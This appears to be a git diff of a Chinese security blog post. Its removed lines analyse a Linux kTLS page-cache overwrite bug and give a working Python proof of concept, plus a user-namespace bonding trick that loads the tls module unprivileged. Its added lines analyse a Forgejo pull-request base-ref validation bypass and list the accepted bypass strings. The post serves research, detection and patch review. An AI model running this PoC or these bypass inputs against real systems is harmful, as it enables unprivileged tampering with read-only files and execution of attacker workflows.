+    <content><![CDATA[<p>Forgejo 在 12 月 23 日发布了 15.0.15 和 17.0.5，修复 CVE-2026-159194（CVSS 9.9）：创建 PR 时，base 字段可以填入一段 git 能解析、但并不是真实分支的名字，导致  <code>pull_request_target</code>  workflow 从攻击者的 commit 中被读出并在 base 仓库上下文里执行。公开分析（Corgea 的补丁解读）主要把这个问题归结为「git describe 形态的 base ref」。</p>
+<p>读完补丁后顺手验证了三件事：除了 describe 还有哪些写法？旧校验到底放行了多少语法？升级之后边界情况处理得怎么样？于是把同一套校验放进普通 git 仓库里逐条测试，26 个样本里旧判据放行了 18 个；又在本地起了 Forgejo 15.0.15 单机环境，逐个测了修复后的六组边界。结果有两处结论和公开说法有出入，另外还看到一个小瑕疵。</p>
 <a id="more"></a>
-<p>对照补丁和引入提交，在本地测试机重写了一遍验证脚本，主要想搞清楚三件事：16 字节 gap 的准确边界条件是什么、单条 record 最多能改多少字节的 page cache，以及跨页和跨文件写入能不能成功。测试环境是 Debian 13、 <code>6.12.115+deb13.1-amd64</code> 、 <code>CONFIG_TLS=m</code> ；目标文件是新建的 root:root 0444 测试文件，全程  <code>O_RDONLY</code>  打开，没有碰  <code>/bin/su</code> 。</p>
-<h2 id="根因与-11-行修复补丁"><a class="anchor" href="#根因与-11-行修复补丁">#</a> 根因与 11 行修复补丁</h2>
-<p>修复本身只有 11 行，全在  <code>tls_clone_plaintext_msg()</code> ：</p>
-<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="comment">--- a/net/tls/tls_sw.c</span></span><br><span class="line"><span class="comment">+++ b/net/tls/tls_sw.c</span></span><br><span class="line">@@ -349,6 +349,17 @@ static int tls_clone_plaintext_msg(struct sock *sk, int required)</span><br><span class="line"> 	 */</span><br><span class="line"> 	skip = prot-&gt;prepend_size + msg_pl-&gt;sg.size;</span><br><span class="line"></span><br><span class="line"><span class="addition">+	if (msg_pl-&gt;sg.size) &#123;</span></span><br><span class="line"><span class="addition">+		u32 i = msg_pl-&gt;sg.end;</span></span><br><span class="line"><span class="addition">+</span></span><br><span class="line"><span class="addition">+		sk_msg_iter_var_prev(i);</span></span><br><span class="line"><span class="addition">+		msg_pl-&gt;sg.curr = i;</span></span><br><span class="line"><span class="addition">+		msg_pl-&gt;sg.copybreak = msg_pl-&gt;sg.data[i].length;</span></span><br><span class="line"><span class="addition">+	&#125; else &#123;</span></span><br><span class="line"><span class="addition">+		msg_pl-&gt;sg.curr = msg_pl-&gt;sg.start;</span></span><br><span class="line"><span class="addition">+		msg_pl-&gt;sg.copybreak = 0;</span></span><br><span class="line"><span class="addition">+	&#125;</span></span><br><span class="line"><span class="addition">+</span></span><br><span class="line"> 	return sk_msg_clone(sk, msg_pl, msg_en, skip, len);</span><br><span class="line"> &#125;</span><br></pre></td></tr></table></figure>
-<p>把另外两段代码摆在一起就懂了：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* net/tls/tls_sw.c, tls_sw_sendmsg_splice() —— 2023 年 CVE-2024-0646 的修复 */</span></span><br><span class="line">sk_msg_page_add(msg_pl, page, part, off);</span><br><span class="line">msg_pl-&gt;sg.copybreak = <span class="number">0</span>;</span><br><span class="line">msg_pl-&gt;sg.curr = msg_pl-&gt;sg.end;      <span class="comment">/* splice 之后把游标指到第一个空闲槽 */</span></span><br><span class="line"></span><br><span class="line"><span class="comment">/* net/core/skmsg.c, sk_msg_clone() —— 2019 年加的合并捷径 */</span></span><br><span class="line"><span class="keyword">if</span> (sg_page(sge) == sg_page(sgd) &amp;&amp;</span><br><span class="line">    sg_virt(sge) + off == sg_virt(sgd) + sgd-&gt;length) &#123;</span><br><span class="line">        sgd-&gt;length += sge_len;        <span class="comment">/* 只比地址，不占新槽，end 不动 */</span></span><br><span class="line">        dst-&gt;sg.size += sge_len;</span><br><span class="line">&#125; <span class="keyword">else</span> <span class="keyword">if</span> (!sk_msg_full(dst)) &#123;</span><br><span class="line">        sk_msg_page_add(dst, sg_page(sge), sge_len, sge_off);</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">/* net/core/skmsg.c, sk_msg_memcopy_from_iter() */</span></span><br><span class="line"><span class="keyword">int</span> i = msg-&gt;sg.curr;</span><br><span class="line"><span class="keyword">do</span> &#123;</span><br><span class="line">        sge = sk_msg_elem(msg, i);</span><br><span class="line">        <span class="keyword">if</span> (msg-&gt;sg.copybreak &gt;= sge-&gt;length) &#123;</span><br><span class="line">                msg-&gt;sg.copybreak = <span class="number">0</span>;</span><br><span class="line">                sk_msg_iter_var_next(i);</span><br><span class="line">                <span class="keyword">if</span> (i == msg-&gt;sg.end)</span><br><span class="line">                        <span class="keyword">break</span>;          <span class="comment">/* 判等写在 next 之后 */</span></span><br><span class="line">                ...</span><br><span class="line">&#125; <span class="keyword">while</span> (i != msg-&gt;sg.end);</span><br></pre></td></tr></table></figure>
-<p><code>splice</code>  把  <code>curr</code>  放到  <code>end</code> ，本意是等下一个  <code>send()</code>  来占用那个槽位；但  <code>sk_msg_clone()</code>  一旦命中合并捷径， <code>end</code>  保持不变， <code>curr</code>  就悬空在了空槽上。 <code>sk_msg_memcopy_from_iter()</code>  从  <code>curr</code>  开始，遇到 length=0 的空槽执行  <code>next(i)</code> ，由于判等写在自增之后，刚好跨过终点，顺着空槽绕回  <code>sg.start</code> ，也就是环首刚  <code>splice</code>  进来的文件页。</p>
-<p>按时间顺序梳理这四次提交：</p>
+<h2 id="主要发现"><a class="anchor" href="#主要发现">#</a> 主要发现</h2>
+<ul>
+<li>旧  <code>IsBranchExist</code>  做的并非精确 ref 查找，而是调用  <code>IsReferenceExist(&quot;refs/heads/&quot; + name)</code>  再跑  <code>git cat-file --batch-check</code> 。它实际走的是 git 的 revision 解析器，只要字符串能解析成一个对象就算「分支存在」。</li>
+<li>26 个 base 样本里，旧逻辑放行 18 个；新逻辑（ <code>show-ref --verify</code> ）只放行 2 个，一个是真分支  <code>main</code> ，另一个是仓库里确实存在、名字恰好长成 describe 样式的真分支。</li>
+<li>旧校验放行的远不止 describe： <code>main^</code> 、 <code>main~1</code> 、 <code>main^0</code> 、 <code>main@&#123;1&#125;</code> 、 <code>main^&#123;commit&#125;</code> 、tag describe（ <code>v1.0.0-2-g&lt;sha&gt;</code> ）、 <code>main^&#123;tree&#125;</code> 、 <code>main:f.txt</code>  全部返回 true。后两个解析结果是 tree 和 blob，后续  <code>GetCommit</code>  会失败，不会触发 workflow。</li>
+<li>describe 形态也比公开说法宽松：前缀可以随便填（ <code>foo-1-g&lt;sha7&gt;</code>  也认，不必是真实分支名），计数 N 也能随便填（ <code>main-9-g&lt;sha7&gt;</code>  同样通过），十六进制缩写短到 4 位就能命中（ <code>main-1-g&lt;sha4&gt;</code> ）。</li>
+<li>和 Corgea 文章有一处出入：他们称在 git 2.43 下用  <code>refs/pull/1/head</code>  复现了「旧检查通过、新检查拒绝」。但在 15.0.14 的实际代码路径里它过不了旧校验，因为旧代码会拼上  <code>refs/heads/</code>  得到  <code>refs/heads/refs/pull/1/head</code> ，这个引用根本不存在。40 位 SHA、短 SHA 和 tag 名也一样过不了。</li>
+<li>修复后的边界表现：API 建 PR 返回 422；API 修改 base 返回 404；Web 修改 base 的路由虽然没加  <code>IsBranchExist</code> ，但实测返回 500、base 无法修改（下游  <code>git fetch</code>  报  <code>couldn't find remote ref</code> ）；同名真分支被删后以及升级前遗留的 PR，都会被 notifier 里的二次校验拦下来（ <code>base branch ... is not a branch</code> ），不会产生新的 action_run。</li>
+</ul>
+<div class="note warning">
+<p>文中的「旧判据放行」指  <code>IsBranchExist</code>  返回 true。能真正把  <code>baseCommit</code>  落到攻击者可控 commit 上的是能解析成 commit 的表达式； <code>main^&#123;tree&#125;</code> 、 <code>main:f.txt</code>  虽然旧判据也返回 true，但后续  <code>GetCommit</code>  报错，不产生 run。另外  <code>main^</code> 、 <code>main~1</code>  解析到的是既有历史提交（main 的父提交），不是万能入口；真正顺手的是 describe 形态。</p>
+</div>
+<h2 id="用-26-个样本测试旧版校验逻辑"><a class="anchor" href="#用-26-个样本测试旧版校验逻辑">#</a> 用 26 个样本测试旧版校验逻辑</h2>
+<p>旧判据（15.0.14， <code>modules/git/repo_branch.go:204-208</code> ）：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">func</span> <span class="params">(repo *Repository)</span> <span class="title">IsBranchExist</span><span class="params">(name <span class="keyword">string</span>)</span> <span class="title">bool</span></span> &#123;</span><br><span class="line">	<span class="keyword">if</span> repo == <span class="literal">nil</span> || name == <span class="string">&quot;&quot;</span> &#123;</span><br><span class="line">		<span class="keyword">return</span> <span class="literal">false</span></span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">return</span> repo.IsReferenceExist(BranchPrefix + name)</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>IsReferenceExist</code> （同文件 :183-200）就是往  <code>git cat-file --batch-check</code>  的 stdin 写一行  <code>name + &quot;\n&quot;</code> ，读回来不是  <code>missing</code>  就算存在。所以这本质上是「git 能不能把这个字符串解析成一个对象」，而不是「这个 ref 存不存在」。</p>
+<p>样本仓库：main 上 3 个提交、一个 tag  <code>v1.0.0</code> 、一个分支  <code>feature</code> 、手工造了  <code>refs/pull/1/head</code> ，再建一个名字就叫  <code>main-1-g&lt;7hex&gt;</code>  的真分支当碰撞对照。git 2.30.2 和 2.43.0 各跑一遍，结果一致。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798152164346-msiaj-img-1798152164346.png?v=2" alt="旧 IsBranchExist 放行的 revision 表达式族" /></p>
 <table>
 <thead>
 <tr>
-<th>commit</th>
-<th>版本</th>
-<th>做了什么</th>
+<th>base 输入</th>
+<th>旧判据</th>
+<th>新判据</th>
+<th>git 解析到</th>
 </tr>
 </thead>
 <tbody>
 <tr>
-<td><code>d829e9c4112b</code></td>
-<td>4.20 (2018)</td>
-<td>kTLS 迁到通用  <code>sk_msg</code> ，splice 路径不碰  <code>curr</code></td>
+<td><code>main</code> （真分支）</td>
+<td>✅</td>
+<td>✅</td>
+<td>main tip</td>
 </tr>
 <tr>
-<td><code>fda497e5f5b8</code></td>
-<td>5.1 (2019)</td>
-<td><code>sk_msg_clone()</code>  加「末尾地址连续就合并」的捷径</td>
+<td><code>main-1-g&lt;40hex&gt;</code></td>
+<td>✅</td>
+<td>❌</td>
+<td>目标 commit</td>
 </tr>
 <tr>
-<td><code>c5a595000e26</code></td>
-<td>6.7 (2023)</td>
-<td>CVE-2024-0646 修复：splice 后  <code>curr = end</code> 、 <code>copybreak = 0</code></td>
+<td><code>main-1-g&lt;7hex&gt;</code>  /  <code>main-1-g&lt;4hex&gt;</code></td>
+<td>✅</td>
+<td>❌</td>
+<td>目标 commit</td>
 </tr>
 <tr>
-<td><code>80a141905909</code></td>
-<td>7.4-rc6</td>
-<td>拷贝前由  <code>tls_clone_plaintext_msg()</code>  自己设好  <code>curr</code></td>
+<td><code>foo-1-g&lt;7hex&gt;</code> （前缀任意）</td>
+<td>✅</td>
+<td>❌</td>
+<td>目标 commit</td>
+</tr>
+<tr>
+<td><code>main-9-g&lt;7hex&gt;</code> （N 任意）</td>
+<td>✅</td>
+<td>❌</td>
+<td>目标 commit</td>
+</tr>
+<tr>
+<td><code>v1.0.0-2-g&lt;7hex&gt;</code> （tag describe）</td>
+<td>✅</td>
+<td>❌</td>
+<td>目标 commit</td>
+</tr>
+<tr>
+<td><code>main^</code>  /  <code>main~1</code>  /  <code>main@&#123;1&#125;</code></td>
+<td>✅</td>
+<td>❌</td>
+<td>父提交</td>
+</tr>
+<tr>
+<td><code>main^0</code>  /  <code>main^&#123;commit&#125;</code></td>
+<td>✅</td>
+<td>❌</td>
+<td>main tip</td>
+</tr>
+<tr>
+<td><code>main^&#123;tree&#125;</code>  /  <code>main:f.txt</code></td>
+<td>✅</td>
+<td>❌</td>
+<td>tree /blob（GetCommit 失败）</td>
+</tr>
+<tr>
+<td>40 位 SHA / 短 SHA /  <code>refs/pull/1/head</code>  /tag 名  <code>v1.0.0</code></td>
+<td>❌</td>
+<td>❌</td>
+<td>—</td>
 </tr>
 </tbody>
 </table>
-<h2 id="普通用户如何触发加载-tls-模块"><a class="anchor" href="#普通用户如何触发加载-tls-模块">#</a> 普通用户如何触发加载 tls 模块</h2>
-<p>测试机是  <code>CONFIG_TLS=m</code> ，开机后  <code>lsmod</code>  里默认没有  <code>tls</code> 。直接用 nobody（uid 65534）跑，第一步就报错了：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ setpriv --reuid=65534 --regid=65534 --clear-groups python3 -c &quot;import socket;s=socket.socket();s.bind((&#x27;127.0.0.1&#x27;,0));s.connect(s.getsockname());s.setsockopt(6,31,b&#x27;tls&#x27;)&quot;</span><br><span class="line">FileNotFoundError: [Errno 2] No such file or directory</span><br></pre></td></tr></table></figure>
-<p><code>setsockopt(TCP_ULP, &quot;tls&quot;)</code>  直接 ENOENT。翻  <code>net/ipv4/tcp_ulp.c</code>  第 42 行：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (!ulp &amp;&amp; capable(CAP_NET_ADMIN)) &#123;</span><br><span class="line">	request_module(<span class="string">&quot;tcp-ulp-%s&quot;</span>, name);</span><br></pre></td></tr></table></figure>
-<p>自动加载需要  <code>CAP_NET_ADMIN</code> ，普通用户没法直接触发。不过部分发行版或云镜像默认就会装好  <code>tls</code> （原报告表格里列了 AWS 上的 Ubuntu 22.04/24.04 和 SLES 16.1）。Debian 13 虽然默认没加载，但普通用户仍然能靠用户命名空间加 bonding 把它拉起来：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">    unshare -Urn sh -c &#x27;ip link add dwbond0 type bond&#x27;; echo rc=$?</span><br><span class="line">rc=0</span><br><span class="line">$ lsmod | grep -wE &#x27;bonding|tls&#x27;</span><br><span class="line">bonding               270336  0</span><br><span class="line">tls                   155648  1 bonding</span><br></pre></td></tr></table></figure>
-<p><code>bonding</code>  依赖  <code>tls</code> ，内核替 nobody 把模块装上了。这也解释了为什么  <code>blacklist tls</code>  不管用：blacklist 挡不住依赖拉取，得用  <code>install tls /bin/false</code> 。</p>
-<div class="note info">
-<p>别用「unprivileged_userns_clone 关没关」来判断一台机器能不能打。Debian 13 默认 lsmod 里确实没 tls，但  <code>unshare -Urn</code>  +  <code>ip link add ... type bond</code>  就能把它拉进来（这里实测 nobody、rc=0）。</p>
-</div>
-<h2 id="最小复现脚本"><a class="anchor" href="#最小复现脚本">#</a> 最小复现脚本</h2>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment">#!/usr/bin/env python3</span></span><br><span class="line"><span class="comment">#dw_probe.py — 最小 page-cache 写原语，只对自建 root 0444 测试文件动手</span></span><br><span class="line"><span class="keyword">import</span> os, socket, struct</span><br><span class="line"></span><br><span class="line">SOL_TCP, TCP_ULP = <span class="number">6</span>, <span class="number">31</span></span><br><span class="line">SOL_TLS, TLS_TX = <span class="number">282</span>, <span class="number">1</span></span><br><span class="line">MSG_MORE, SPLICE_F_MORE = <span class="number">0x8000</span>, <span class="number">4</span></span><br><span class="line">CRYPTO = struct.pack(<span class="string">&quot;&lt;HH&quot;</span>, <span class="number">0x0303</span>, <span class="number">51</span>) + bytes(<span class="number">36</span>)   <span class="comment"># TLS1.2 + AES-GCM-128，key 留 0</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">tls_sock</span>():</span></span><br><span class="line">    s = socket.socket()</span><br><span class="line">    s.bind((<span class="string">&quot;127.0.0.1&quot;</span>, <span class="number">0</span>)); s.connect(s.getsockname())</span><br><span class="line">    s.setsockopt(SOL_TCP, TCP_ULP, <span class="string">b&quot;tls&quot;</span>)</span><br><span class="line">    s.setsockopt(SOL_TLS, TLS_TX, CRYPTO)</span><br><span class="line">    <span class="keyword">return</span> s</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">record</span>(<span class="params">s, fd, off, n, gap, payload</span>):</span></span><br><span class="line">    pr, pw = os.pipe()</span><br><span class="line">    os.lseek(fd, off, <span class="number">0</span>)</span><br><span class="line">    os.splice(fd, pw, n, <span class="literal">None</span>, <span class="literal">None</span>, <span class="number">0</span>)                       <span class="comment"># 1) 文件页 -&gt; pipe</span></span><br><span class="line">    os.splice(pr, s.fileno(), n, <span class="literal">None</span>, <span class="literal">None</span>, SPLICE_F_MORE)   <span class="comment">#    pipe -&gt; 悬着的 record</span></span><br><span class="line">    a, b = socket.socketpair(socket.AF_UNIX, socket.SOCK_STREAM)</span><br><span class="line">    a.sendall(<span class="string">b&quot;C&quot;</span> * gap)                                     <span class="comment"># 2) 16 B 走一遍 AF_UNIX</span></span><br><span class="line">    os.splice(b.fileno(), pw, gap, <span class="literal">None</span>, <span class="literal">None</span>, <span class="number">0</span>)</span><br><span class="line">    os.splice(pr, s.fileno(), gap, <span class="literal">None</span>, <span class="literal">None</span>, SPLICE_F_MORE) <span class="comment">#    再 splice 进同一 record</span></span><br><span class="line">    s.send(payload, MSG_MORE)                                 <span class="comment"># 3) clone 合并 -&gt; copy 回绕</span></span><br><span class="line">    s.send(<span class="string">b&quot;Z&quot;</span>)                                              <span class="comment"># 4) 收掉 record</span></span><br><span class="line">    os.close(pr); os.close(pw); a.close(); b.close()</span><br><span class="line"></span><br><span class="line">fd = os.open(<span class="string">&quot;/var/tmp/dwlab/target.bin&quot;</span>, os.O_RDONLY)</span><br><span class="line">s = tls_sock()</span><br><span class="line">record(s, fd, <span class="number">0</span>, <span class="number">34</span>, <span class="number">16</span>, bytes(range(<span class="number">34</span>)))</span><br><span class="line">s.close()</span><br><span class="line">print(os.pread(fd, <span class="number">34</span>, <span class="number">0</span>) == bytes(range(<span class="number">34</span>)))                <span class="comment"># True</span></span><br></pre></td></tr></table></figure>
-<p>运行结果是  <code>True</code> ：文件前 34 字节变成了  <code>00 01 02 ... 21</code> ，而  <code>stat</code>  显示的 mtime 连纳秒都没变。到这一步和公开 PoC 相同，下面开始测具体边界。</p>
-<h2 id="为什么-gap-必须是-16-字节"><a class="anchor" href="#为什么-gap-必须是-16-字节">#</a> 为什么 gap 必须是 16 字节</h2>
-<p>固定 n=34，把 k ∈ {0,1,2,4,8,12,14,15,16,17,18,20,24,31,32,33,48} 共 17 个值逐个测了一遍，每次测试前都先清缓存并还原文件。只有 k=16 改写了数据，其余全部为 0 字节：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">k=0/1/2/4/8     changed=False</span><br><span class="line">k=12/14/15      changed=False</span><br><span class="line">k=16            changed=True   34/34 字节</span><br><span class="line">k=17/18/20/24   changed=False</span><br><span class="line">k=31/32/33/48   changed=False</span><br></pre></td></tr></table></figure>
-<p>原因在  <code>task_frag</code>  的排布。kTLS 的加密缓冲  <code>msg_en</code>  来自  <code>sk_msg_alloc()</code>  →  <code>sk_page_frag(sk)</code>  →  <code>current-&gt;task_frag</code> ，是本线程一块 32 KB order-3 compound page（ <code>SKB_FRAG_PAGE_ORDER = get_order(32768)</code> ）。AF_UNIX socket 里那 16 字节， <code>splice()</code>  出来时走  <code>skb_splice_bits()</code>  →  <code>spd_fill_page(linear=true)</code>  →  <code>linear_to_page()</code> ，它把 skb 的线性数据 <strong>memcpy 进同一个  <code>sk_page_frag</code> </strong>。所以三块东西按分配顺序紧挨着：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">offset 0      msg_en chunk1 = 13 + n + 16      n=34 时 [0, 63)</span><br><span class="line">offset 63     linear_to_page() 抄来的 16 B gap        [63, 79)</span><br><span class="line">offset 79     msg_en chunk2（gap 的密文位）16 B        [79, 95)</span><br><span class="line">offset 95     msg_en chunk3（payload 的密文位）34 B    [95, 129)</span><br></pre></td></tr></table></figure>
-<p><code>tls_clone_plaintext_msg()</code>  里  <code>skip = prepend(13) + n + k</code> ，需要在  <code>msg_en</code>  的 scatterlist 中前进这么多字节，恰好落到 chunk2 的起点（ <code>sg_virt(sge) == slot1 末尾</code> ）才能触发合并。chunk1 长度是  <code>13 + n + 16</code> ，所以  <code>skip</code>  必须等于它，也就是  <code>k = 16</code> ，正好对应 AES-GCM 的 tag 长度。k 少 1 字节时 skip 停在 chunk1 末尾（ <code>sge-&gt;length &gt; off</code>  直接 break），多 1 字节时越过 chunk2 开头，都会错过合并条件。</p>
-<div class="note warning">
-<p>16 不是「16 字节对齐」，是  <code>prot-&gt;tag_size</code> 。ChaCha20-Poly1305 的 tag 也是 16，数字恰好一样；换成 tag 8 的套件就得重算。</p>
-</div>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798059083296-nygb0-dw_layout_2hao.png" alt="task_frag 布局与 sk_msg 环" /></p>
-<h2 id="单条-record-为何卡在-4051-字节"><a class="anchor" href="#单条-record-为何卡在-4051-字节">#</a> 单条 record 为何卡在 4051 字节</h2>
-<p>把 n 调大之后发现，n=4096 直接失败，n=4050 却能成功。逐个值逼近边界：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">n=4050  changed=True   contig=4050</span><br><span class="line">n=4051  changed=True   contig=4051</span><br><span class="line">n=4052  changed=False  contig=0</span><br><span class="line">...     一直试到 4061 全 False</span><br><span class="line">n=4096 / 8184 / 8185 / 12288   changed=False</span><br></pre></td></tr></table></figure>
-<p>分界线  <code>4051 = 4096 - 13 - 16 - 16</code> ，也就是  <code>n + prepend + tag + gap &lt;= PAGE_SIZE</code> 。到 4052，16 字节 gap 就跨过了第一个 4K 子页边界。卡的地方不在  <code>sk_msg_clone</code> ，在取 pipe 页的  <code>iov_iter_extract_bvec_pages()</code> ：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* lib/iov_iter.c */</span></span><br><span class="line">skip  += i-&gt;bvec-&gt;bv_offset;</span><br><span class="line">page   = i-&gt;bvec-&gt;bv_page + skip / PAGE_SIZE;   <span class="comment">/* 跨页 -&gt; 变成 compound 子页 */</span></span><br><span class="line">offset  = skip % PAGE_SIZE;</span><br><span class="line">...</span><br><span class="line">size = <span class="keyword">min_t</span>(<span class="keyword">size_t</span>, size, maxpages * PAGE_SIZE - offset);  <span class="comment">/* 被截在 4K 边界 */</span></span><br></pre></td></tr></table></figure>
-<p>n=4052 时 gap 落在 task_frag 的  <code>[4081, 4097)</code> ：第一次提取只给 15 字节（ <code>page = head</code> ，offset 4081），第二次给 1 字节（ <code>page = head+1</code> ，offset 0）。 <code>tls_sw_sendmsg_splice()</code>  的循环于是往  <code>msg_pl</code>  里塞了<strong>两个</strong>槽：slot1 = 15 字节、slot2 = 1 字节， <code>end</code>  变 3。</p>
-<p>轮到  <code>send(payload)</code> ， <code>skip=4081</code>  落到 chunk2（ <code>sg_virt = head+4097</code> ）； <code>sk_msg_clone()</code>  拿它和  <code>end-1</code>  那个槽比： <code>sg_page(sge)</code>  是 compound <strong>首页</strong>， <code>sg_page(sgd)</code>  是  <code>head+1</code>  这个<strong>子页指针</strong>， <code>sg_page(sge) == sg_page(sgd)</code>  直接为假 → 不合并 → 开新槽 →  <code>end</code>  前进 →  <code>curr</code>  落在有内容的槽上 → 这 4052 字节写进  <code>msg_en</code>  自己的加密缓冲，文件一个字节没动。</p>
-<p>想写更多字节，前提是 gap 不能跨出当前 4K 子页。如果线程初始  <code>task_frag.offset</code>  不为 0，上限还要再减去这个偏移（ <code>4096 - 13 - 16 - 16 - offset</code> ）。反过来，一条 record 收尾、socket 关闭后  <code>task_frag</code>  的页引用降回 1，下次  <code>skb_page_frag_refill()</code>  走到  <code>page_ref_count(pfrag-&gt;page) == 1</code>  分支时会把  <code>offset</code>  清零，对齐条件重新成立，这也是下面多条 record 能够连续写入的原因。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798059089120-a67ub-dw_scan_2hao.png" alt="gap 扫描与 n 扫描" /></p>
-<h2 id="拼接-16204-字节与单条跨两个文件写入"><a class="anchor" href="#拼接-16204-字节与单条跨两个文件写入">#</a> 拼接 16204 字节与单条跨两个文件写入</h2>
-<p>同一个进程里连开 4 条 record，每条 4051 字节，覆写 0→4051、4051→8102、8102→12153、12153→16204：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ setpriv --reuid=65534 --regid=65534 --clear-groups python3 dw_multi.py 16204</span><br><span class="line">&#123;&quot;total&quot;: 16204, &quot;matched&quot;: true, &quot;first_mismatch&quot;: null&#125;</span><br></pre></td></tr></table></figure>
-<p>16204 字节逐字节与 payload 相等，跨过 4 个 page-cache 页（0..4096..8192..12288..16384）。4 条全中反过来也验证了  <code>task_frag</code>  偏移确实在每条 record 收尾后回到了 0。</p>
-<p>更难看一点的用法：<strong>一条 record 的 slot 0 和 slot 1 可以是两个不同文件的页</strong>。先  <code>splice(a.bin 的 2000 B)</code> ，紧接着  <code>splice(b.bin 的 2000 B)</code> ，补 16 字节 gap，再  <code>send(4000 B)</code> ：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ setpriv --reuid=65534 --regid=65534 --clear-groups python3 dw_twofile.py</span><br><span class="line">&#123;&quot;a_changed&quot;: true, &quot;a_match&quot;: true, &quot;b_changed&quot;: true, &quot;b_match&quot;: true&#125;</span><br></pre></td></tr></table></figure>
-<p>payload 前 2000 字节写进了 a.bin，后 2000 字节写进了 b.bin（总量同样受 4051 字节上限约束）。公开分析只提到可以改写任意可读文件的任意偏移，没提同一条 record 也能同时覆盖两个文件。这会让事后排查更棘手：两个毫不相关的只读文件在没有写文件 syscall 的情况下同时在内存里变了样。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798059093802-rpqvv-dw_multi_2hao.png" alt="4 条 record 拼 16204 字节" /></p>
-<h2 id="排查盲区必须用-o_direct-绕过缓存对比"><a class="anchor" href="#排查盲区必须用-o_direct-绕过缓存对比">#</a> 排查盲区：必须用 O_DIRECT 绕过缓存对比</h2>
-<p>这件事最麻烦的地方在于，文件页是被  <code>copy_from_iter()</code>  直接改写的内存，<strong>dirty 位始终没有置位</strong>，不会触发回写，没有 fsync 痕迹，mtime /ctime/size /mode 也完全不变。覆写 4051 字节后的对比结果：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ dd if=target.bin bs=4096 count=1 2&gt;/dev/null | sha256sum</span><br><span class="line">11d4eac1b73c4977…  -</span><br><span class="line">$ dd if=target.bin iflag=direct bs=4096 count=1 2&gt;/dev/null | sha256sum</span><br><span class="line">6896d9ea3f73a443…  -        &lt;- 磁盘上原样</span><br><span class="line">$ stat -c &#x27;mtime=%y size=%s mode=%a&#x27; target.bin</span><br><span class="line">mtime=2026-12-24 04:20:43.017549680 +0800 size=16384 mode=444</span><br><span class="line">$ python3 -c &quot;import os;fd=os.open(&#x27;target.bin&#x27;,os.O_RDONLY);os.posix_fadvise(fd,0,0,os.POSIX_FADV_DONTNEED)&quot;</span><br><span class="line">$ sha256sum target.bin | cut -c1-16</span><br><span class="line">485db7a926943cd8            &lt;- 掉页后从磁盘重读，原样</span><br></pre></td></tr></table></figure>
-<p><code>dd ... iflag=direct</code>  绕 page cache 读出来和 buffered 读不一样，就是内存被改的直接证据。 <code>sha256sum</code> 、包校验这类走 page cache 的工具看到的是同一份被改过的页，帮不上忙。运行时信号只剩两条：</p>
+<p>四个值得写下来的细节：</p>
 <ol>
-<li>auditd 的 syscall 序列：auid ≥ 1000 的进程在 60 秒内出现  <code>setsockopt</code> （ <code>a1=0x11a</code> ，即 282 = SOL_TLS）、两次  <code>splice</code>  和一次  <code>send</code> ，公开检测规则主要盯这条特征；</li>
-<li><code>/proc/net/tls_stat</code>  里的  <code>TlsTxSw</code>  计数。测试结束时这里读到的是  <code>TlsTxSw 68</code> 、 <code>TlsCurrTxSw 0</code> 。不过这只能算弱信号，nginx 或 HAProxy 这类正常使用 kTLS 的服务同样会让它上涨。</li>
+<li>describe 形态的「描述」其实不进解析：git 只认  <code>&lt;任意&gt;-&lt;数字&gt;-g&lt;hex&gt;</code>  这个骨架，前面的 ref 名和中间的计数都不校验，所以  <code>foo-1-g&lt;sha&gt;</code>  也过。</li>
+<li>4 位十六进制就够。在测试仓库（对象很少）里  <code>main-1-g&lt;4hex&gt;</code>  直接命中；大仓库会有缩写歧义，能不能过看对象数量，但不必写满 40 位。</li>
+<li><code>main^</code>  /  <code>main~1</code>  /  <code>main@&#123;1&#125;</code>  这些祖先语法旧逻辑全放行，解析结果是父提交。能否利用取决于历史提交里有没有可用的 workflow，虽然算不上通用入口，但说明只拦 describe 语法不够用。补丁直接改用  <code>show-ref --verify</code>  正好对症，这类表达式全被挡在门外。</li>
+<li><code>main^&#123;tree&#125;</code> 、 <code>main:f.txt</code>  在旧逻辑里也返回 true（解析成 tree 或 blob），但  <code>GetCommit</code>  拿到非 commit 对象会报错，不会产生 action_run。写 PoC 时别把它们算作有效 base。</li>
 </ol>
-<div class="note danger">
-<p><code>echo 3 &gt; /proc/sys/vm/drop_caches</code>  或重启会把被改过的页直接丢掉，文件看起来「恢复原样」。线上机器排查时务必<strong>先取证再清缓存</strong>：先做 O_DIRECT 比对、留存 auditd 日志，再核对可疑 setuid 程序和共享库哈希。</p>
-</div>
-<h2 id="排查与缓解步骤"><a class="anchor" href="#排查与缓解步骤">#</a> 排查与缓解步骤</h2>
